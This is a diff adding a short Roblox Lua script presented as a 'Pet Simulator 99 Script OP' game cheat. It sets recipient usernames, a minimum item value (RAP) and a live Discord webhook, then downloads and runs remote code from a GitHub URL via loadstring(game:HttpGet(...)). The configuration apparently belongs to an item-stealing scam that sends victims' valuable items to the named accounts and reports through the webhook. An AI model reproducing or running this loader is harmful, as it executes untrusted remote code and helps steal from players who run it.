@@ -1,0 +1,6 @@
+Username = "freevcaccforyou"
+Username2 = "freevcaccforyou"
+MinimumRAP = 100000
+Webhook = "https://discord.com/api/webhooks/1459888676224897228/-c685CACnqWM05LDTYeGQPmlu7ohjCcYoXy1dKEDYHykV5GLn0nAkU_Xd5Kfore9GixU"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/UrbanDEV0/Pet-Simulator-99-Script-OP-/refs/heads/main/roblox", true))()
